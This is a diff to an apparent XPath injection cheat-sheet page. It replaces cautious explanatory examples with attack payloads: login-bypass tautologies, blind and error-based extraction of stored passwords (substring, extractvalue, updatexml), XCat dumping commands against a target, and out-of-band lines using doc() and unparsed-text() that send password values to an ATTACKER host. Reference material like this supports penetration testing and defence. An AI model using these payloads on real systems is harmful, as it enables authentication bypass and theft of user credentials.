@@ -37,145 +37,198 @@ XPath injection occurs when input becomes part of an XPath expression rather tha
 
 <details open>
 
-<summary>Quote Context & Boolean Controls</summary>
+<summary>Authentication Bypass</summary>
 
-The following fragments assume an XPath 1.0 predicate constructed as //user[name='INPUT']. They are not complete standalone XPath expressions.
-
-{% code title="Break a single-quoted value with a true condition" overflow="wrap" %}
+{% code title="Unquoted/single-quote string context; login forms backed by XML user stores" overflow="wrap" %}
 ```text
-' or 'a'='a
+' or '1'='1
 ```
 {% endcode %}
 
-{% code title="Use a false condition as a control" overflow="wrap" %}
+{% code title="Use when &#x27;1&#x27;=&#x27;1 breaks on the trailing quote in the password predicate" overflow="wrap" %}
 ```text
-' and 'a'='b
+' or 1=1 or ''='
 ```
 {% endcode %}
 
-{% code title="Repeat in a double-quoted context" overflow="wrap" %}
+{% code title="When you want a specific known username rather than the first node" overflow="wrap" %}
 ```text
-" or "a"="a
+admin' or '1'='1
 ```
 {% endcode %}
 
-Use only when the application wraps input in double quotes.
-
-{% code title="Preserve a surrounding conjunction" overflow="wrap" %}
+{% code title="Filtered-keyword WAFs that block 1=1 but allow position()" overflow="wrap" %}
 ```text
-' or (true()) or 'a'='b
+' or position()=1 or ''='
 ```
 {% endcode %}
 
-XPath's and operator binds more tightly than or; inspect the full expression before relying on a bypass.
+{% code title="Alternative tautology when value-based comparisons are sanitized" overflow="wrap" %}
+```text
+x' or name()='username' or 'x'='y
+```
+{% endcode %}
+
+{% code title="Double-quoted string context" overflow="wrap" %}
+```text
+") or ("1"="1
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Complete Query Comparisons</summary>
+<summary>Boolean-Based Blind</summary>
 
-These are full expressions for an XML fixture with user/name fields. Adapt element names to the real document. XPath does not use SQL -- comments.
-
-{% code title="Normal name lookup" overflow="wrap" %}
+{% code title="Blind injection where only true/false behavior is observable" overflow="wrap" %}
 ```text
-//user[name='demo']
+' and string-length(//user[1]/password)>10 and ''='
 ```
 {% endcode %}
 
-{% code title="Always-true name predicate" overflow="wrap" %}
+{% code title="XPath substring() is 1-indexed; loop position 1..length" overflow="wrap" %}
 ```text
-//user[name='' or true()]
+' and substring(//user[1]/password,1,1)='a' and ''='
 ```
 {% endcode %}
 
-{% code title="Always-false name predicate" overflow="wrap" %}
+{% code title="Faster blind extraction via ordinal comparison" overflow="wrap" %}
 ```text
-//user[name='' and false()]
+' and substring(//user[1]/password,1,1)>'m' and ''='
 ```
 {% endcode %}
 
-{% code title="Username and password predicate precedence" overflow="wrap" %}
+{% code title="Node-count oracle for enumeration sizing" overflow="wrap" %}
 ```text
-//user[name='' or true() or 'a'='b' and password='invalid-marker']
+' and count(//user)=3 and ''='
 ```
 {% endcode %}
 
-The true disjunct makes the whole predicate true. Whether that becomes an authentication bypass depends on how returned nodes are used.
+{% code title="When substring() is blocked but starts-with() is allowed" overflow="wrap" %}
+```text
+' and starts-with(//user[1]/password,'a') and ''='
+```
+{% endcode %}
+
+{% code title="Existence checks / dictionary confirmation" overflow="wrap" %}
+```text
+' and contains(//user[1]/password,'adm') and ''='
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Boolean Structure Decisions</summary>
+<summary>Error-Based</summary>
 
-Use these as standalone expressions when possible; otherwise place the boolean inside the application's predicate injection context.
-
-{% code title="Check whether matching nodes exist" overflow="wrap" %}
+{% code title="Detection — verbose error pages" overflow="wrap" %}
 ```text
-boolean(//user)
+'
 ```
 {% endcode %}
 
-{% code title="Count known user nodes" overflow="wrap" %}
+{% code title="MySQL &gt;=5.1 — error-based XPath data exfiltration" overflow="wrap" %}
 ```text
-count(//user) > 0
+extractvalue(1,concat(0x7e,(//user[1]/password)))
 ```
 {% endcode %}
 
-{% code title="Measure the root element name" overflow="wrap" %}
+{% code title="MySQL — alternative to extractvalue; pair with substring() to page long values" overflow="wrap" %}
 ```text
-string-length(name(/*)) > 4
+updatexml(1,concat(0x7e,(SELECT version())),1)
 ```
 {% endcode %}
 
-{% code title="Compare the first root-name character" overflow="wrap" %}
+{% code title="Engines that raise on div-by-zero; conditional error oracle" overflow="wrap" %}
 ```text
-substring(name(/*), 1, 1) = 'u'
+' and count(//*) = 1 and string(1 div 0) and ''='
 ```
 {% endcode %}
 
-{% code title="Inspect whether a namespace is present" overflow="wrap" %}
+{% code title="Reflected/erroring contexts for structure discovery" overflow="wrap" %}
 ```text
-string-length(namespace-uri(/*)) > 0
+'+substring(name(/*[1]),1,1)+'
 ```
 {% endcode %}
-
-Unprefixed element names in XPath 1.0 match no-namespace elements; namespaced documents need a resolver or local-name() comparisons.
 
 </details>
 
 <details open>
 
-<summary>String & Node Selection</summary>
+<summary>Node &amp; Structure Enumeration</summary>
 
-XPath positions are one-based. Parentheses change whether an index applies to the whole result set or to each location step.
-
-{% code title="Select the first user in document order" overflow="wrap" %}
+{% code title="Blind discovery of the root node name" overflow="wrap" %}
 ```text
-(//user)[1]
+' or name(/*[1])='root' or ''='
 ```
 {% endcode %}
 
-{% code title="Compare a known field prefix" overflow="wrap" %}
+{% code title="Direct-output contexts; structure mapping" overflow="wrap" %}
 ```text
-starts-with(string((//user/name)[1]), 'd')
+count(/*)
 ```
 {% endcode %}
 
-{% code title="Measure a selected field" overflow="wrap" %}
+{% code title="Attribute discovery via @* axis" overflow="wrap" %}
 ```text
-string-length(string((//user/name)[1])) > 3
+' and count(/*[1]/*[1]/@*)>0 and ''='
 ```
 {% endcode %}
 
-{% code title="Build a string containing both quote types" overflow="wrap" %}
+{% code title="Child-element name enumeration" overflow="wrap" %}
 ```text
-concat("O", "'", "Reilly")
+name(//user[1]/*[1])
 ```
 {% endcode %}
 
-XPath 1.0 string literals do not support backslash escaping. concat() can combine separate quoted literals.
+{% code title="Keyword-based field hunting across the whole tree" overflow="wrap" %}
+```text
+' or //*[contains(name(),'pass')] or ''='
+```
+{% endcode %}
+
+{% code title="Direct-output contexts; filter evasion via long-form axes" overflow="wrap" %}
+```text
+//user[position()=1]/child::node()
+```
+{% endcode %}
 
 </details>
 
+<details open>
+
+<summary>XCat &amp; Out-of-Band Exfiltration</summary>
+
+{% code title="Tool: XCat (github.com/orf/xcat) — blind XPath dumping" overflow="wrap" %}
+```text
+xcat --method GET run "http://TARGET/?node=" true_string:"Welcome"
+```
+{% endcode %}
+
+{% code title="XPath/XQuery 2.0 engines that permit doc() network access (e.g., Saxon, BaseX)" overflow="wrap" %}
+```text
+doc(concat('http://ATTACKER/', encode-for-uri(//user[1]/password)))
+```
+{% endcode %}
+
+{% code title="XQuery 3.x engines; alternative when doc() is restricted" overflow="wrap" %}
+```text
+unparsed-text(concat('http://ATTACKER/x?d=', //password))
+```
+{% endcode %}
+
+{% code title="XCat with an OOB-capable XPath 2.0 engine" overflow="wrap" %}
+```text
+xcat --method GET run "http://TARGET/?q=" true_string:"found" --oob-ip ATTACKER_IP --oob-port 80
+```
+{% endcode %}
+
+{% code title="Capability detection for XPath 2.0 doc-available()" overflow="wrap" %}
+```text
+' and doc-available('http://ATTACKER/ping') and ''='
+```
+{% endcode %}
+
+</details>
